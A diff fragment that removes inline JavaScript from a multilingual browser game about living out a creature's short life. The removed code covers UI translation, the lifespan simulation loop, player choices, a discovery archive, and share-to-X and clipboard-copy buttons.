-      setText("label-crossroad", t.crossroad);
-      setText("label-daily-log", t.dailyLog);
-      setText("btn-pause", state.paused ? t.btnResume : t.btnPause);
-      setText("btn-speed", `${t.speedPrefix}${state.speed}x`);
-      setText("btn-skip-end", t.btnSkipEnd);
-      setText("btn-reincarnate-early", t.btnReincarnateEarly);
-
-      setText("epilogue-heading", t.epilogueHeading);
-      setText("card-label-title", t.cardLabelTitle);
-      setText("card-label-lifespan", t.cardLabelLifespan);
-      setText("card-label-place", t.cardLabelPlace);
-      setText("card-label-memory", t.cardLabelMemory);
-      setText("card-label-closing", t.cardLabelClosing);
-      setText("btn-share-x-text", t.btnShareX);
-      setText("btn-next-life-text", t.btnNextLife);
-      setText("btn-copy-text", t.btnCopy);
-      setText("btn-epilogue-archive-text", t.btnViewArchive);
-      setText("modal-archive-title", t.archiveBtn);
-      setText("promo-badge", t.promoBadge);
-      setText("promo-title", t.promoTitle);
-      setHTML("promo-desc", t.promoDesc);
-      setText("promo-btn-text", t.promoBtn);
-      setText("promo-close-text", t.promoClose);
-
-      document.querySelectorAll(".archive-filter-btn").forEach(btn => {
-        const cat = btn.dataset.cat;
-        btn.textContent = cat === "all" ? t.filterAll : (t.categories[cat] || cat);
-      });
-
-      if (state.creature) {
-        const c = state.creature;
-        const unitStr = t.units[c.unit] || c.unit;
-        setText("life-name", getCreatureDisplayName(c));
-        setText("life-category", t.categories[c.category] || c.category);
-        setText("life-birthplace", getCreaturePlace(c));
-        setText("life-unit", unitStr);
-
-        // 選択肢が表示中なら選択肢も即座に翻訳
-        const choicePanel = document.getElementById("choice-panel");
-        if (choicePanel && !choicePanel.classList.contains("hidden")) {
-          setText("choice-prompt", getBiomeStoryText(c, "chPrompt"));
-          setText("btn-choice-a", getBiomeStoryText(c, "chA"));
-          setText("btn-choice-b", getBiomeStoryText(c, "chB"));
-        }
-
-        // ログ履歴も即座に翻訳
-        rerenderLogsForCurrentLang();
-
-        // エピローグカードも即座に翻訳
-        setText("card-name", getCreatureDisplayName(c));
-        setText("card-lifespan", `${state.age} ${unitStr}`);
-        setText("card-birthplace", getCreaturePlace(c));
-        setText("card-highlight", getBiomeStoryText(c, state.highlightKey || "ecology"));
-        setText("card-closing", `「${getBiomeStoryText(c, "closing")}」`);
-        setText("card-new-badge", state.isNewDiscovery ? t.cardNewBadge : t.cardKnownBadge);
-        updateLifeUI();
-      }
-      if (!document.getElementById("archive-modal").classList.contains("hidden")) {
-        renderArchiveGrid();
-      }
-      updateArchiveBadges();
-    }
-
-    function appendLogByKey(key, highlight = false) {
-      if (!state.creature) return;
-      state.logKeys.push({ key, highlight });
-      const text = getBiomeStoryText(state.creature, key);
-      const logBox = document.getElementById("life-log");
-      const p = document.createElement("p");
-      p.className = `log-entry ${highlight ? "text-amber-100 border-l-2 border-amber-300/60 pl-3" : "text-slate-200/90"}`;
-      p.textContent = text;
-      logBox.appendChild(p);
-      logBox.scrollTop = logBox.scrollHeight;
-      if (highlight) state.highlightKey = key;
-    }
-
-    function startNewLife() {
-      ensureAudioStarted();
-      if (state.timer) clearInterval(state.timer);
-
-      const undiscovered = UNIQUE_CREATURES.filter(c => !discoveredMap[c.id]);
-      const pool = (undiscovered.length > 0 && Math.random() < 0.72) ? undiscovered : UNIQUE_CREATURES;
-      const creature = pool[Math.floor(Math.random() * pool.length)];
-
-      const spanRange = Math.max(0, creature.maxLife - creature.minLife);
-      const maxAge = creature.minLife + Math.floor(Math.random() * (spanRange + 1));
-
-      state.creature = creature;
-      state.age = 0;
-      state.maxAge = Math.max(1, maxAge);
-      state.paused = false;
-      state.shownEvents = new Set();
-      state.choiceShown = false;
-      state.logKeys = [];
-      state.highlightKey = "ecology";
-
-      applyBiomeTheme(creature.biome);
-      triggerSceneBurst(22);
-      playGentleNote(523.25, 2.5);
-
-      const t = I18N[currentLang];
-      document.getElementById("life-name").textContent = getCreatureDisplayName(creature);
-      document.getElementById("life-category").textContent = t.categories[creature.category] || creature.category;
-      document.getElementById("life-coords").textContent = creature.coords;
-      document.getElementById("life-birthplace").textContent = getCreaturePlace(creature);
-      document.getElementById("life-unit").textContent = t.units[creature.unit] || creature.unit;
-      document.getElementById("life-log").innerHTML = "";
-      document.getElementById("choice-panel").classList.add("hidden");
-      document.getElementById("btn-pause").textContent = t.btnPause;
-
-      appendLogByKey("ev0", true);
-      updateLifeUI();
-      showScreen("screen-life");
-
-      startSimulationLoop();
-    }
-
-    function startSimulationLoop() {
-      if (state.timer) clearInterval(state.timer);
-      const intervalMs = Math.max(350, Math.round(1350 / state.speed));
-      state.timer = setInterval(tickLife, intervalMs);
-    }
-
-    function tickLife() {
-      if (state.paused || !state.creature) return;
-
-      const c = state.creature;
-      const step = Math.max(1, Math.ceil(state.maxAge / 14));
-      state.age = Math.min(state.maxAge, state.age + step);
-
-      const ratio = state.age / state.maxAge;
-
-      if (ratio >= 0.3 && !state.shownEvents.has(1)) {
-        state.shownEvents.add(1);
-        appendLogByKey("ecology", false);
-        triggerSceneBurst(14);
-        playGentleNote(392.00, 2.2);
-      }
-
-      if (ratio >= 0.52 && !state.choiceShown) {
-        state.choiceShown = true;
-        state.paused = true;
-        document.getElementById("choice-prompt").textContent = getBiomeStoryText(c, "chPrompt");
-        document.getElementById("btn-choice-a").textContent = getBiomeStoryText(c, "chA");
-        document.getElementById("btn-choice-b").textContent = getBiomeStoryText(c, "chB");
-        document.getElementById("choice-panel").classList.remove("hidden");
-        updateLifeUI();
-        return;
-      }
-
-      if (ratio >= 0.78 && !state.shownEvents.has(2)) {
-        state.shownEvents.add(2);
-        appendLogByKey("ev2", true);
-        triggerSceneBurst(14);
-        playGentleNote(329.63, 2.4);
-      }
-
-      updateLifeUI();
-
-      if (state.age >= state.maxAge) {
-        finishLife();
-      }
-    }
-
-    function resolveChoice(optionKey) {
-      if (!state.creature) return;
-      const c = state.creature;
-      document.getElementById("choice-panel").classList.add("hidden");
-      if (optionKey === "a") {
-        appendLogByKey("chALog", true);
-        const bonus = Math.max(1, Math.round((c.maxLife - c.minLife) * 0.25));
-        state.maxAge = Math.max(state.age + 1, state.maxAge + bonus);
-      } else {
-        appendLogByKey("chBLog", true);
-      }
-      state.paused = false;
-      triggerSceneBurst(18);
-      playGentleNote(440.00, 2.5);
-      updateLifeUI();
-    }
-
-    function updateLifeUI() {
-      if (!state.creature) return;
-      const t = I18N[currentLang];
-      const ratio = Math.min(1, state.age / state.maxAge);
-
-      document.getElementById("life-age").textContent = state.age;
-      document.getElementById("life-progress-bar").style.width = `${Math.round(ratio * 100)}%`;
-      document.getElementById("life-pulse-text").textContent = state.paused ? t.pausedText : t.breathing;
-
-      let stageText = t.stageYouth;
-      let weatherText = t.weatherDawn;
-      let seasonEn = "Spring of Life";
-
-      if (ratio >= 0.85) {
-        stageText = t.stageEnd;
-        weatherText = t.weatherNight;
-        seasonEn = "Quiet Dusk";
-      } else if (ratio >= 0.65) {
-        stageText = t.stageTwilight;
-        weatherText = t.weatherDusk;
-        seasonEn = "Autumn Glow";
-      } else if (ratio >= 0.35) {
-        stageText = t.stageMature;
-        weatherText = t.weatherDay;
-        seasonEn = "Summer Breeze";
-      } else if (ratio >= 0.15) {
-        stageText = t.stagePrime;
-        weatherText = t.weatherDay;
-        seasonEn = "Morning Sun";
-      }
-
-      document.getElementById("life-stage-label").textContent = stageText;
-      document.getElementById("scene-weather-badge").textContent = weatherText;
-      document.getElementById("life-season-hint").textContent = seasonEn;
-    }
-
-    function finishLife() {
-      if (state.timer) clearInterval(state.timer);
-      const c = state.creature;
-      if (!c) return;
-
-      const t = I18N[currentLang];
-      const unitStr = t.units[c.unit] || c.unit;
-      const isNew = !discoveredMap[c.id];
-      state.isNewDiscovery = isNew;
-
-      const prevBest = discoveredMap[c.id]?.bestAge || 0;
-      discoveredMap[c.id] = {
-        bestAge: Math.max(prevBest, state.age),
-        lastSeen: Date.now()
-      };
-      saveArchive();
-
-      playGentleNote(261.63, 3.5);
-
-      document.getElementById("card-name").textContent = getCreatureDisplayName(c);
-      document.getElementById("card-subtitle").textContent = `${c.subtitle}  /  ${c.name_en}`;
-      document.getElementById("card-lifespan").textContent = `${state.age} ${unitStr}`;
-      document.getElementById("card-birthplace").textContent = getCreaturePlace(c);
-      document.getElementById("card-highlight").textContent = getBiomeStoryText(c, state.highlightKey || "ecology");
-      document.getElementById("card-closing").textContent = `「${getBiomeStoryText(c, "closing")}」`;
-      document.getElementById("card-new-badge").textContent = isNew ? t.cardNewBadge : t.cardKnownBadge;
-
-      showScreen("screen-epilogue");
-
-      const totalPlays = incrementPlayCount();
-      if (totalPlays === 2 || totalPlays === 5) {
-        setTimeout(openPromoModal, 900);
-      }
-    }
-
-    // =========================================================================
-    // 9. X（Twitter）シェア＆クリップボード書き写し
-    // =========================================================================
-    const SITE_URL = "https://burosuta.github.io/ephemeral-life/";
-    const CREATOR_MENTION = "@SirokuroBS";
-
-    function buildShortShareText() {
-      const c = state.creature;
-      if (!c) return "";
-      const t = I18N[currentLang];
-      const unitStr = t.units[c.unit] || c.unit;
-      const count = Object.keys(discoveredMap).length;
-      const total = UNIQUE_CREATURES.length;
-      const placeShort = getCreaturePlace(c).split("・")[0];
-
-      if (currentLang === "en") {
-        return `Born as a ${c.name_en} in ${placeShort}, I lived for ${state.age} ${unitStr} before returning to the earth. (${count}/${total} lives) ${CREATOR_MENTION} #EphemeralLife`;
-      }
-      if (currentLang === "zh") {
-        return `我作为「${c.name_zh}」诞生于${placeShort}，度过了${state.age}${unitStr}的时光后静静归于自然。（记忆标本：${count}/${total}种） ${CREATOR_MENTION} #瞬息生命录`;
-      }
-      return `私は『${c.name}』として${placeShort}に生まれ、${state.age}${unitStr}の生涯を静かに終えました。（記憶の標本：${count}/${total}種） ${CREATOR_MENTION} #瞬く命の記録`;
-    }
-
-    function shareToX() {
-      const text = buildShortShareText();
-      const url = `https://twitter.com/intent/tweet?text=${encodeURIComponent(text)}&url=${encodeURIComponent(SITE_URL)}`;
-      window.open(url, "_blank", "noopener,noreferrer");
-    }
-
-    function copyRecordToClipboard() {
-      const text = `${buildShortShareText()}\n${SITE_URL}`;
-      const textarea = document.createElement("textarea");
-      textarea.value = text;
-      textarea.style.position = "fixed";
-      textarea.style.opacity = "0";
-      document.body.appendChild(textarea);
-      textarea.select();
-      try {
-        document.execCommand("copy");
-        showToast(I18N[currentLang].toastCopied);
-      } catch (e) {}
-      document.body.removeChild(textarea);
-    }
-
-    // =========================================================================
-    // 10. 記憶の標本（図鑑モーダル）の描画
-    // =========================================================================
-    let currentArchiveFilter = "all";
-
-    function renderArchiveGrid() {
-      const grid = document.getElementById("archive-grid");
-      grid.innerHTML = "";
-      const t = I18N[currentLang];
-
-      const filtered = currentArchiveFilter === "all"
-        ? UNIQUE_CREATURES
-        : UNIQUE_CREATURES.filter(c => c.category === currentArchiveFilter);
-
-      filtered.forEach(c => {
-        const record = discoveredMap[c.id];
-        const card = document.createElement("div");
-        const unitStr = t.units[c.unit] || c.unit;
-
-        if (record) {
-          card.className = "rounded-2xl p-4 bg-white/10 border border-teal-200/25 space-y-2 transition-all hover:bg-white/15";
-          card.innerHTML = `
-            <div class="flex items-start justify-between gap-2">
-              <div>
-                <span class="text-[10px] tracking-widest text-teal-200/80 block">${t.categories[c.category] || c.category}</span>
-                <h4 class="text-base text-white tracking-wider font-medium mt-0.5">${getCreatureDisplayName(c)}</h4>
-                <span class="text-[11px] font-en italic text-slate-400">${c.subtitle}</span>
-              </div>
-              <span class="text-[11px] px-2 py-0.5 rounded-full bg-amber-300/15 text-amber-100 shrink-0">
-                ${t.longestRecord}${record.bestAge}${unitStr}
-              </span>
-            </div>
-            <p class="text-xs text-slate-300/90 leading-relaxed">${getBiomeStoryText(c, "ecology")}</p>
-            <p class="text-[10px] text-slate-400 pt-1 border-t border-white/10">${getCreaturePlace(c)}</p>
-          `;
-        } else {
-          card.className = "rounded-2xl p-4 bg-white/[0.03] border border-white/10 space-y-2 opacity-60";
-          card.innerHTML = `
-            <div>
-              <span class="text-[10px] tracking-widest text-slate-500 block">${t.categories[c.category] || c.category}</span>
-              <h4 class="text-base text-slate-400 tracking-wider mt-0.5">？？？</h4>
-              <span class="text-[11px] font-en italic text-slate-500">${t.unknownCreature}</span>
-            </div>
-            <p class="text-xs text-slate-500 leading-relaxed">${t.unknownHint}</p>
-          `;
-        }
-        grid.appendChild(card);
-      });
-    }
-
-    function openArchiveModal() {
-      renderArchiveGrid();
-      document.getElementById("archive-modal").classList.remove("hidden");
-    }
-
-    function closeArchiveModal() {
-      document.getElementById("archive-modal").classList.add("hidden");
-    }
-
-    // =========================================================================
-    // 11. イベントリスナーの確実なバインド＆初回操作での自動音声起動
-    // =========================================================================
-    function bindAllEvents() {
-      // デフォルトで音オンのため、画面への最初のタップ／クリックでWeb Audioを自動起動
-      const unlockAudioOnFirstGesture = () => {
-        if (soundEnabled) {
-          ensureAudioStarted();
-        }
-        document.removeEventListener("pointerdown", unlockAudioOnFirstGesture);
-        document.removeEventListener("keydown", unlockAudioOnFirstGesture);
-      };
-      document.addEventListener("pointerdown", unlockAudioOnFirstGesture);
-      document.addEventListener("keydown", unlockAudioOnFirstGesture);
-
-      document.querySelectorAll(".lang-btn").forEach(btn => {
-        btn.addEventListener("click", () => setLanguage(btn.dataset.lang));
-      });
-
-      document.getElementById("btn-sound").addEventListener("click", (e) => {
-        e.stopPropagation();
-        toggleSound();
-      });
-      document.getElementById("btn-start").addEventListener("click", startNewLife);
-      document.getElementById("btn-next-life").addEventListener("click", startNewLife);
-      document.getElementById("btn-reincarnate-early").addEventListener("click", startNewLife);
-
-      document.getElementById("btn-choice-a").addEventListener("click", () => resolveChoice("a"));
-      document.getElementById("btn-choice-b").addEventListener("click", () => resolveChoice("b"));
-
-      document.getElementById("btn-pause").addEventListener("click", () => {
-        if (!document.getElementById("choice-panel").classList.contains("hidden")) return;
-        state.paused = !state.paused;
-        const t = I18N[currentLang];
-        document.getElementById("btn-pause").textContent = state.paused ? t.btnResume : t.btnPause;
-        updateLifeUI();
-      });
-
-      document.getElementById("btn-speed").addEventListener("click", () => {
-        state.speed = state.speed === 1 ? 2 : (state.speed === 2 ? 4 : 1);
-        const t = I18N[currentLang];
-        document.getElementById("btn-speed").textContent = `${t.speedPrefix}${state.speed}x`;
-        if (!state.paused) startSimulationLoop();
-      });
-
-      document.getElementById("btn-skip-end").addEventListener("click", () => {
-        if (!state.creature) return;
-        state.age = state.maxAge;
-        finishLife();
-      });
-
-      document.getElementById("btn-share-x").addEventListener("click", shareToX);
-      document.getElementById("btn-copy-record").addEventListener("click", copyRecordToClipboard);
-
-      document.getElementById("btn-open-archive").addEventListener("click", openArchiveModal);
-      document.getElementById("btn-intro-archive").addEventListener("click", openArchiveModal);
-      document.getElementById("btn-epilogue-archive").addEventListener("click", openArchiveModal);
-      document.getElementById("btn-close-archive").addEventListener("click", closeArchiveModal);
-
-      document.getElementById("archive-modal").addEventListener("click", (e) => {
-        if (e.target.id === "archive-modal") closeArchiveModal();
-      });
-
-      document.getElementById("btn-promo-close").addEventListener("click", closePromoModal);
-      document.getElementById("promo-modal").addEventListener("click", (e) => {
-        if (e.target.id === "promo-modal") closePromoModal();
-      });
-
-      document.querySelectorAll(".archive-filter-btn").forEach(btn => {
-        btn.addEventListener("click", () => {
-          currentArchiveFilter = btn.dataset.cat;
-          document.querySelectorAll(".archive-filter-btn").forEach(b => {
-            b.className = b === btn
-              ? "archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-teal-400/25 border border-teal-300/40 text-teal-100"
-              : "archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-white/5 border border-white/10 text-slate-300 hover:bg-white/10";
-          });
-          renderArchiveGrid();
-        });
-      });
-
-      setLanguage("ja");
-      updateArchiveBadges();
-      ensureAudioStarted();
-    }
-
-    if (document.readyState === "loading") {
-      document.addEventListener("DOMContentLoaded", bindAllEvents);
-    } else {
-      bindAllEvents();
-    }
-  </script>
 </body>
 </html>
